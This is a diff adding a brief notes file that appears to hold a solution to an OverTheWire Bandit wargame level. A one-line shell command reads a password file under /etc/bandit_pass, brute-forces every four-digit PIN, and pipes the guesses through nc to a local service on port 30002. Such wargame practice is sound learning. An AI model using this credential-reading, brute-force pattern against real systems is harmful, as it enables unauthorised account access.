@@ -1,0 +1,6 @@
+pass-1: 
+
+password=$(cat /etc/bandit_pass/bandit24); for i in {0000..9999}; do echo -e "$password $i"; done | nc localhost 30002 | grep -A 1 Correct! | tail -n +2 | awk '{print $NF}'
+
+pass: 
+
